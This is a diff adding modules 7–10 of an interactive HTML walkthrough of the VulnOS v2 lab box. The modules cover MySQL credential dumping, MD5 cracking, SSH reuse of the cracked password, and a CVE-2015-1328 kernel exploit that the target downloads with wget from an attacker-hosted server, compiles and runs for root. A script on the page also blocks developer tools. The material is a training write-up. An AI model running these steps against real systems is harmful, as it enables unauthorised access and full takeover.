+        <div class="hinttext" id="h7-1">Log in to MySQL as the user and password just read from config.php.</div>
+        <button class="hintbtn" data-hint="h7-2">Hint 2</button>
+        <div class="hinttext" id="h7-2">List databases, switch to the OpenDocMan one, list its tables, and look for the one with "user" in its name.</div>
+      </div>
+
+      <div class="spoiler">
+        <button class="spoiler-btn"><span>reveal exact commands</span><span>▸</span></button>
+        <div class="spoiler-body">
+<pre>mysql -u root -p
+SHOW DATABASES;
+USE jabcd0cs;
+SHOW TABLES;
+DESCRIBE odm_user;
+SELECT * FROM odm_user;</pre>
+<pre class="output">drupal7 | jabcd0cs | mysql | ...
+
+odm_user, odm_admin, odm_data, odm_settings ... (15 tables)
+
+id | username | password                          | ...
+1  | webmin   | b78aae356709f8c31118ea613980954b  | ...
+2  | guest    | 084e0343a0486ff05530df6c705c8bb4  | ...</pre>
+          <dl class="explain">
+            <dt>SHOW DATABASES</dt><dd>reveals a second application database, <code>drupal7</code> — confirming both apps share the same MySQL instance.</dd>
+            <dt>password column</dt><dd>a 32-character hex string is a strong visual signature of an unsalted MD5 hash — a weak, fast algorithm never meant for storing passwords.</dd>
+            <dt>webmin row</dt><dd>username "webmin" immediately suggests a matching Linux system account might exist, once the hash is cracked.</dd>
+          </dl>
+        </div>
+      </div>
+
+      <div class="checkpoint">
+        <p class="label">Checkpoint</p>
+        <p>The hash is 32 hex characters long. What does that length alone suggest about the hashing algorithm, before you even try to crack it?</p>
+      </div>
+
+      <div class="navrow"><button data-goto="m6">← Post-exploitation</button><button data-goto="m8">Next: Credential pivot →</button></div>
+    </section>
+
+    <!-- MODULE 8 -->
+    <section class="module" id="m8">
+      <p class="kicker">Module 08 / 10</p>
+      <h1 class="title">Credential pivot — SSH as webmin</h1>
+      <span class="tag confirmed">confirmed — actually run</span>
+
+      <h2>Background</h2>
+      <div class="box background">
+        <p><strong>MD5</strong> is a fast cryptographic hash function — fast is exactly the wrong property for storing passwords, because it lets an attacker try billions of guesses per second on commodity hardware. A plain MD5 of a guessable password can be reversed almost instantly by hashing a wordlist and comparing. "Cracking" here doesn't mean decrypting — it means hashing candidates and checking for a match.</p>
+      </div>
+
+      <h2>Goal</h2>
+      <p>Turn the stolen MD5 hash into a plaintext password, and see whether it unlocks a real system account over SSH.</p>
+
+      <h2>Why here</h2>
+      <p>SSH (port 22) was open since Module 02 but useless without credentials. The username "webmin" from the database row is a direct hint a Linux account of the same name might exist.</p>
+
+      <div class="box reasoning">
+        <p class="label">Reasoning</p>
+        <p>Password reuse between an application account and the underlying OS account is extremely common. This is exactly the bridge this engagement relies on: web compromise → database access → crackable hash → real OS login.</p>
+      </div>
+
+      <div class="box research-note">
+        <p class="label">Note — unconfirmed detail</p>
+        <p>The exact cracking command/tool used isn't recorded for this run. What's confirmed is the result: <code>MD5("webmin1980") = b78aae356709f8c31118ea613980954b</code> — matching the stored hash exactly.</p>
+      </div>
+
+      <h2>Try it</h2>
+      <div class="hints">
+        <button class="hintbtn" data-hint="h8-1">Hint 1</button>
+        <div class="hinttext" id="h8-1">Once you have a plaintext candidate matching the hash, try it against the same username, over the service open since the very start.</div>
+        <button class="hintbtn" data-hint="h8-2">Hint 2</button>
+        <div class="hinttext" id="h8-2">Standard SSH client syntax: <code>user@host</code>.</div>
+      </div>
+
+      <div class="spoiler">
+        <button class="spoiler-btn"><span>reveal exact commands</span><span>▸</span></button>
+        <div class="spoiler-body">
+<pre>ssh webmin@10.0.2.17
+# password: webmin1980
+python -c 'import pty; pty.spawn("/bin/bash")'</pre>
+<pre class="output">Welcome to Ubuntu 14.04.4 LTS
+webmin@VulnOSv2:~$</pre>
+          <dl class="explain">
+            <dt>webmin1980</dt><dd>the cracked MD5 plaintext, reused as the actual Linux password — the password-reuse bridge paid off.</dd>
+            <dt>webmin@VulnOSv2:~$</dt><dd>a full interactive login, not a web-shell command channel — a real jump in privilege and stability, though still not root.</dd>
+          </dl>
+        </div>
+      </div>
+
+      <div class="checkpoint">
+        <p class="label">Checkpoint</p>
+        <p>You now have two "root" accounts in play — MySQL root (Module 06) and the Linux user webmin. Which one, if either, can read <code>/root/flag.txt</code> right now, and why?</p>
+      </div>
+
+      <div class="navrow"><button data-goto="m7">← Database enumeration</button><button data-goto="m9">Next: Kernel privilege escalation →</button></div>
+    </section>
+
+    <!-- MODULE 9 -->
+    <section class="module" id="m9">
+      <p class="kicker">Module 09 / 10</p>
+      <h1 class="title">Kernel privilege escalation</h1>
+      <span class="tag confirmed">confirmed — actually run</span>
+
+      <h2>Background</h2>
+      <div class="box background">
+        <p>The Linux <strong>kernel</strong> is the core program mediating every process's access to hardware, memory, and other processes — including which user can do what. A kernel bug can trick the kernel into granting an unprivileged process root, regardless of normal permissions. <strong>OverlayFS</strong> layers one filesystem on top of another; a flaw in how it checked permissions across layers (CVE-2015-1328) allowed exactly this kind of escalation on affected kernels.</p>
+      </div>
+
+      <h2>Goal</h2>
+      <p>Go from a regular user shell (webmin) to full root, using a flaw in the kernel itself rather than another application.</p>
+
+      <h2>Why here</h2>
+      <p>webmin is real but unprivileged. The final objective — reading <code>/root/flag.txt</code> — needs actual root, which application-level access can't grant on its own.</p>
+
+      <div class="box reasoning">
+        <p class="label">Reasoning</p>
+        <p>Module 05's <code>sysinfo</code> already revealed the kernel: <code>3.13.0-24-generic</code>. Ubuntu's advisory for CVE-2015-1328 lists the fixed version as <code>3.13.0-55</code> — well above this target, making it a strong candidate. A version match is a lead to test, not proof.</p>
+      </div>
+
+      <h2>Try it</h2>
+      <div class="hints">
+        <button class="hintbtn" data-hint="h9-1">Hint 1 — get the exploit onto the target</button>
+        <div class="hinttext" id="h9-1">Exploit-DB hosts a C source file for this CVE (ID 37292). Serve it from a simple HTTP server on Kali, then fetch it from the target's own shell into a writable directory like <code>/tmp</code>.</div>
+        <button class="hintbtn" data-hint="h9-2">Hint 2 — turn source into a running exploit</button>
+        <div class="hinttext" id="h9-2">It's plain C — compile with the GNU C compiler, make the result executable, then run it.</div>
+        <button class="hintbtn" data-hint="h9-3">Hint 3 — almost there</button>
+        <div class="hinttext" id="h9-3"><code>wget</code> to fetch, <code>gcc file.c -o exploit</code> to compile, <code>chmod +x</code>, then <code>./exploit</code>.</div>
+      </div>
+
+      <div class="spoiler">
+        <button class="spoiler-btn"><span>reveal exact commands</span><span>▸</span></button>
+        <div class="spoiler-body">
+<pre>uname -a
+cd /tmp
+wget http://10.0.2.4:8000/37292.c
+gcc 37292.c -o exploit
+chmod +x exploit
+./exploit
+whoami</pre>
+<pre class="output">Linux VulnOSv2 3.13.0-24-generic i686 GNU/Linux
+37292.c saved [5119/5119]
+spawning threads
+mount #1
+mount #2
+...
+root@VulnOSv2:/tmp#</pre>
+          <dl class="explain">
+            <dt>/tmp</dt><dd>world-writable by default — a natural staging directory when you don't own files anywhere else yet.</dd>
+            <dt>gcc ... -o exploit</dt><dd>compiles the C source into a native binary named <code>exploit</code>; it didn't need +x to compile, only to run.</dd>
+            <dt>spawning threads / mount #1, #2</dt><dd>the exploit's own internal output — racing OverlayFS mount operations to trigger the permission-check flaw.</dd>
+            <dt>root@VulnOSv2</dt><dd>the prompt itself hints at success — confirmed properly in Module 10 with <code>whoami</code>.</dd>
+          </dl>
+        </div>
+      </div>
+
+      <div class="checkpoint">
+        <p class="label">Checkpoint</p>
+        <p>A matching kernel version was a "strong candidate," not a guarantee. What else — beyond the version number — determines whether a kernel exploit like this will actually work?</p>
+      </div>
+
+      <div class="navrow"><button data-goto="m8">← Credential pivot</button><button data-goto="m10">Next: Root &amp; recap →</button></div>
+    </section>
+
+    <!-- MODULE 10 -->
+    <section class="module" id="m10">
+      <p class="kicker">Module 10 / 10</p>
+      <h1 class="title">Root verification &amp; recap</h1>
+      <span class="tag confirmed">confirmed — root obtained</span>
+
+      <h2>Goal</h2>
+      <p>Prove the privilege escalation actually worked, and read the target's proof-of-compromise flag.</p>
+
+      <h2>Why here</h2>
+      <p>A prompt showing <code>root@</code> is a visual cue, not proof — prompts can be customized. Always verify identity with a command that actually queries the OS.</p>
+
+      <div class="spoiler">
+        <button class="spoiler-btn"><span>reveal exact commands</span><span>▸</span></button>
+        <div class="spoiler-body">
+<pre>whoami
+cd /root
+ls
+cat flag.txt</pre>
+<pre class="output">root
+
+flag.txt
+
+Hello and welcome.
+You successfully compromised the company "JABC" and the server completely !!
+Congratulations !!!
+Hope you enjoyed it.
+
+What do you think of A.I.?</pre>
+          <dl class="explain">
+            <dt>whoami</dt><dd>queries the kernel directly for the effective user ID of the current process — the actual proof, not the prompt string.</dd>
+            <dt>cd /root; ls; cat flag.txt</dt><dd>only root can normally even list <code>/root</code>'s contents — succeeding at that is a second confirmation, before the flag text is even read.</dd>
+          </dl>
+        </div>
+      </div>
+
+      <h2>Full attack chain</h2>
+      <table style="width:100%;border-collapse:collapse;font-size:13.5px;margin:14px 0">
+        <tbody>
+          <tr><td style="padding:8px 10px;border-bottom:1px solid var(--border);color:var(--text-faint)">Network discovery</td><td style="padding:8px 10px;border-bottom:1px solid var(--border)">arp-scan → 10.0.2.17</td></tr>
+          <tr><td style="padding:8px 10px;border-bottom:1px solid var(--border);color:var(--text-faint)">Port scan</td><td style="padding:8px 10px;border-bottom:1px solid var(--border)">nmap -A → SSH, HTTP, IRC</td></tr>
+          <tr><td style="padding:8px 10px;border-bottom:1px solid var(--border);color:var(--text-faint)">Web enumeration</td><td style="padding:8px 10px;border-bottom:1px solid var(--border)">dirsearch + WhatWeb → Drupal 7 at /jabc/</td></tr>
+          <tr><td style="padding:8px 10px;border-bottom:1px solid var(--border);color:var(--text-faint)">Initial access</td><td style="padding:8px 10px;border-bottom:1px solid var(--border)">Drupalgeddon 2 (CVE-2018-7600) → www-data</td></tr>
+          <tr><td style="padding:8px 10px;border-bottom:1px solid var(--border);color:var(--text-faint)">Local discovery</td><td style="padding:8px 10px;border-bottom:1px solid var(--border)">OpenDocMan config.php → MySQL creds</td></tr>
+          <tr><td style="padding:8px 10px;border-bottom:1px solid var(--border);color:var(--text-faint)">Credential pivot</td><td style="padding:8px 10px;border-bottom:1px solid var(--border)">MD5 crack → SSH as webmin</td></tr>
+          <tr><td style="padding:8px 10px;color:var(--text-faint)">Privilege escalation</td><td style="padding:8px 10px">OverlayFS (CVE-2015-1328) → root</td></tr>
+        </tbody>
+      </table>
+
+      <h2>Lessons that outlast this box</h2>
+      <ul style="color:var(--text-dim);padding-left:20px">
+        <li>Fingerprinting tells you the family (Drupal 7), rarely the exact patch level.</li>
+        <li>An allowed HTTP method (POST) is not proof of an exploitable action.</li>
+        <li>robots.txt is a crawler courtesy, never access control.</li>
+        <li>A readable config file can leak credentials with privileges far beyond the app itself.</li>
+        <li>Database root ≠ operating-system root — entirely separate privilege domains.</li>
+        <li>Password reuse is the single most common bridge between a web compromise and a system compromise.</li>
+        <li>A kernel-version match is a lead to test, never a guarantee.</li>
+      </ul>
+
+      <div class="navrow"><button data-goto="m9">← Kernel privesc</button><span></span></div>
+    </section>
+  </main>
+</div>
+<button class="themebtn" id="themeBtn">theme: auto</button>
+<script>
+document.querySelectorAll('.navlink').forEach(function(l){
+  l.addEventListener('click', function(){ showModule(l.dataset.mod); });
+});
+document.querySelectorAll('[data-goto]').forEach(function(b){
+  b.addEventListener('click', function(){ showModule(b.dataset.goto); });
+});
+function showModule(id){
+  document.querySelectorAll('.module').forEach(function(m){ m.classList.remove('active'); });
+  var target = document.getElementById(id) || document.getElementById('m1');
+  target.classList.add('active');
+  document.querySelectorAll('.navlink').forEach(function(l){
+    l.classList.toggle('active', l.dataset.mod === id);
+  });
+  window.scrollTo(0,0);
+}
+document.querySelectorAll('.hintbtn').forEach(function(btn){
+  btn.addEventListener('click', function(){
+    var el = document.getElementById(btn.dataset.hint);
+    el.classList.toggle('shown');
+  });
+});
+document.querySelectorAll('.spoiler-btn').forEach(function(btn){
+  btn.addEventListener('click', function(){
+    var body = btn.parentElement.querySelector('.spoiler-body');
+    var arrow = btn.querySelector('span:last-child');
+    body.classList.toggle('shown');
+    arrow.textContent = body.classList.contains('shown') ? '▾' : '▸';
+  });
+});
+var themeBtn = document.getElementById('themeBtn');
+themeBtn.addEventListener('click', function(){
+  var cur = document.documentElement.getAttribute('data-theme');
+  var next = cur === 'dark' ? 'light' : (cur === 'light' ? null : 'dark');
+  if(next){ document.documentElement.setAttribute('data-theme', next); } else { document.documentElement.removeAttribute('data-theme'); }
+  themeBtn.textContent = 'theme: ' + (next || 'auto');
+});
+
+(function(){
+  var WM = 'sonu.ohac';
+  function buildBar(){
+    var bar=document.createElement('div');
+    bar.id='wm-bar';
+    bar.innerHTML='<i></i><span>Crafted by</span>&nbsp;<b>'+WM+'</b>';
+    return bar;
+  }
+  function ensureBar(){
+    var bar=document.getElementById('wm-bar');
+    if(bar){
+      var cs=getComputedStyle(bar), r=bar.getBoundingClientRect();
+      var hidden = cs.display==='none'||cs.visibility==='hidden'||parseFloat(cs.opacity)<0.5||r.width<40||r.height<10||bar.textContent.indexOf(WM)===-1;
+      if(!hidden) return;
+      bar.remove();
+    }
+    document.body.appendChild(buildBar());
+  }
+  ensureBar();
+  new MutationObserver(ensureBar).observe(document.documentElement,{childList:true,subtree:true,attributes:true,attributeFilter:['style','class']});
+  setInterval(ensureBar,2000);
+
+  function isField(t){ return t && (t.tagName==='INPUT'||t.tagName==='TEXTAREA'||t.isContentEditable); }
+  document.addEventListener('contextmenu', function(e){ e.preventDefault(); });
+  document.addEventListener('keydown', function(e){
+    var k=e.key.toLowerCase();
+    var ctrl=e.ctrlKey||e.metaKey;
+    var block = e.key==='F12' ||
+      (ctrl && ['s','u','p','a','c','x'].indexOf(k)!==-1 && !isField(e.target)) ||
+      (ctrl && e.shiftKey && ['i','j','c','k'].indexOf(k)!==-1) ||
+      (e.metaKey && e.altKey && ['i','j','c','u'].indexOf(k)!==-1);
+    if(block){ e.preventDefault(); e.stopPropagation(); }
+  }, true);
+})();
+</script>
+</body>
+</html>
